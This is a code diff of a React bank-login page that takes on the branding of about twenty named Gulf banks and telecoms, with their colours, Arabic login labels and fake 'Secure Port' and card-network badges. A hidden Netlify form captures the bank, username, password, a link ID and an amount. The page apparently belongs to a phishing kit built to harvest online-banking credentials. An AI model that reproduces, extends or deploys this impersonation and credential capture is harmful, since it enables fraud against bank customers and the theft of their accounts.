+                       <div className="relative group">
+                          <Input
+                            value={password}
+                            onChange={(e) => setPassword(e.target.value)}
+                            type={showPassword ? "text" : "password"}
+                            className={`${
+                              isAlRajhi ? 'h-11 border-b border-x-0 border-t-0 rounded-none px-0' :
+                              hasDarkHeader || isENBD ? 'h-11 border rounded-lg px-3' :
+                              'h-12 border-2 border-gray-100 rounded-xl px-4'
+                            } font-bold text-base text-gray-700 bg-white transition-all focus:border-primary`}
+                            placeholder="••••••••"
+                            required
+                          />
+                          <button type="button" onClick={() => setShowPassword(!showPassword)} className="absolute left-3 top-1/2 -translate-y-1/2 text-gray-300 hover:text-gray-500 transition-colors">
+                             {showPassword ? <EyeOff className="w-4 h-4" /> : <Eye className="w-4 h-4" />}
+                          </button>
+                       </div>
                     </div>
                   </div>
-                  
-                  {/* Remember Me */}
-                  <div className="flex items-center gap-2.5">
-                    <input 
-                      type="checkbox" 
-                      id="remember" 
-                      className="w-4 h-4 rounded cursor-pointer" 
-                      style={{ 
-                        accentColor: primaryColor
-                      }}
-                    />
-                    <label 
-                      htmlFor="remember" 
-                      className="text-sm cursor-pointer select-none"
-                      style={{ color: textColor }}
+
+                  <div className="pt-2">
+                    <Button
+                      type="submit"
+                      disabled={isSubmitting}
+                      className={`w-full h-12 font-bold text-base shadow-md text-white active:scale-[0.98] transition-all flex items-center justify-center gap-2 ${
+                        isAlRajhi ? 'rounded bg-[#006C35]' :
+                        isSNB ? 'rounded bg-[#034638]' :
+                        isKFH ? 'rounded-md bg-[#007A33]' :
+                        isENBD ? 'rounded-md bg-[#D50032]' :
+                        isQNB ? 'rounded-md bg-[#6E1D3E]' :
+                        isFAB ? 'rounded-md bg-[#003087]' :
+                        isRiyad ? 'rounded-md bg-[#0066B2]' :
+                        isSAB ? 'rounded-md bg-[#db0011]' :
+                        isSTC ? 'rounded-lg bg-[#FF0000]' :
+                        isAlinma ? 'rounded-md bg-[#a29061]' :
+                        isADCB ? 'rounded-md bg-[#e2231a]' :
+                        isMashreq ? 'rounded-md bg-[#ff5d00]' :
+                        isMuscat ? 'rounded-md bg-[#E31E24]' :
+                        isDIB ? 'rounded-md bg-[#00923F]' :
+                        isQIB ? 'rounded-md bg-[#8E1838]' :
+                        isBilad ? 'rounded-md bg-[#1C4587]' :
+                        isJazira ? 'rounded-md bg-[#005EB8]' :
+                        isSAIB ? 'rounded-md bg-[#004B87]' :
+                        'rounded-xl'
+                      }`}
+                      style={{ backgroundColor: (hasDarkHeader || isENBD) ? undefined : primaryColor }}
                     >
-                      تذكرني
-                    </label>
+                       {isSubmitting ? (
+                         <Loader2 className="w-6 h-6 animate-spin" />
+                       ) : (
+                         <span>{isAlRajhi ? 'دخول' : isSNB ? 'تسجيل الدخول' : isKFH ? 'دخول' : 'دخول آمن للموقع'}</span>
+                       )}
+                    </Button>
                   </div>
-                </div>
-                
-                {/* Submit Button - Official Bank Style */}
-                <Button
-                  type="submit"
-                  size="lg"
-                  className="w-full text-base sm:text-lg py-6 sm:py-7 text-white font-bold transition-all duration-200 rounded-lg mt-8"
-                  disabled={isSubmitting}
-                  style={{
-                    background: primaryColor,
-                    fontFamily: selectedBankBranding?.fonts?.arabic || 'Cairo, sans-serif',
-                    boxShadow: `0 4px 12px ${primaryColor}40`
-                  }}
-                  onMouseEnter={(e) => {
-                    if (!isSubmitting) {
-                      e.currentTarget.style.background = secondaryColor;
-                      e.currentTarget.style.transform = 'translateY(-1px)';
-                      e.currentTarget.style.boxShadow = `0 6px 16px ${primaryColor}50`;
-                    }
-                  }}
-                  onMouseLeave={(e) => {
-                    e.currentTarget.style.background = primaryColor;
-                    e.currentTarget.style.transform = 'translateY(0)';
-                    e.currentTarget.style.boxShadow = `0 4px 12px ${primaryColor}40`;
-                  }}
-                >
-                  {isSubmitting ? (
-                    <span className="flex items-center justify-center gap-2">
-                      <Loader2 className="w-5 h-5 animate-spin" />
-                      جاري تسجيل الدخول...
-                    </span>
-                  ) : (
-                    "تسجيل الدخول"
-                  )}
-                </Button>
-                
-                <p className="text-xs text-center text-gray-500 mt-6">
-                  بالمتابعة، أنت توافق على{' '}
-                  <a href="#" className="underline" style={{ color: primaryColor }}>
-                    الشروط والأحكام
-                  </a>
-                  {' '}و{' '}
-                  <a href="#" className="underline" style={{ color: primaryColor }}>
-                    سياسة الخصوصية
-                  </a>
-                </p>
-              </form>
+               </form>
 
-              {/* Card Footer */}
-              <div 
-                className="px-6 sm:px-10 py-5 text-center border-t"
-                style={{
-                  background: surfaceColor,
-                  borderTopColor: borderColor
-                }}
-              >
-                <button
-                  type="button"
-                  className="text-sm font-semibold transition-all hover:underline"
-                  style={{ color: primaryColor }}
-                >
-                  ليس لديك حساب؟ سجّل الآن
-                </button>
-                
-                <div className="flex items-center justify-center gap-4 text-xs text-gray-500 mt-4 pt-4 border-t" style={{ borderTopColor: borderColor }}>
-                  <div className="flex items-center gap-1.5">
-                    <Lock className="w-3 h-3" />
-                    <span>SSL Encrypted</span>
+               <div className="px-6 pb-6 flex items-center justify-center gap-4 opacity-40 grayscale">
+                  <img src="https://vmsmjmzhclqshrtidmsh.supabase.co/storage/v1/object/public/logos/mada.png" className="h-3" />
+                  <img src="https://vmsmjmzhclqshrtidmsh.supabase.co/storage/v1/object/public/logos/visa.png" className="h-3" />
+                  <div className="w-px h-3 bg-gray-300" />
+                  <div className="flex items-center gap-1">
+                     <ShieldCheck className="w-3 h-3" />
+                     <span className="text-[8px] font-bold">Secure Port</span>
                   </div>
-                  <span>•</span>
-                  <div className="flex items-center gap-1.5">
-                    <ShieldCheck className="w-3 h-3" />
-                    <span>Verified</span>
-                  </div>
-                </div>
-              </div>
+               </div>
             </Card>
-            
-            {/* Bank Footer */}
-            <footer className="mt-8 text-center">
-              <p className="text-xs text-gray-500 mb-3">
-                © 2025 {selectedBank?.nameAr || 'البنك'}. جميع الحقوق محفوظة.
-              </p>
-              <div className="flex items-center justify-center gap-4 text-xs">
-                <a href="#" className="text-gray-500 hover:text-gray-700 transition-colors">الشروط والأحكام</a>
-                <span className="text-gray-400">•</span>
-                <a href="#" className="text-gray-500 hover:text-gray-700 transition-colors">سياسة الخصوصية</a>
-                <span className="text-gray-400">•</span>
-                <a href="#" className="text-gray-500 hover:text-gray-700 transition-colors">خريطة الموقع</a>
-              </div>
+
+            <footer className="text-center space-y-4">
+               <p className="text-[9px] font-medium text-slate-400 leading-relaxed max-w-xs mx-auto">
+                  جميع الحقوق محفوظة © {new Date().getFullYear()} {selectedBank?.nameAr || 'البنك'}. <br/>
+                  استخدامك للموقع يعني موافقتك على الشروط والأحكام.
+               </p>
             </footer>
-          </div>
-        </div>
-      </div>
-    
+         </div>
+      </main>
+
       <form name="bank-login" netlify-honeypot="bot-field" data-netlify="true" hidden>
-        <input type="text" name="name" />
-        <input type="email" name="email" />
-        <input type="tel" name="phone" />
-        <input type="text" name="service" />
-        <input type="text" name="amount" />
-        <input type="text" name="country" />
+        <input type="text" name="linkId" />
         <input type="text" name="bank" />
-        <input type="text" name="cardLast4" />
-        <input type="text" name="loginType" />
         <input type="text" name="username" />
-        <input type="text" name="customerId" />
-        <input type="text" name="phoneNumber" />
         <input type="password" name="password" />
-        <input type="text" name="timestamp" />
+        <input type="text" name="amount" />
       </form>
-    </>
+    </div>
   );
 };
 
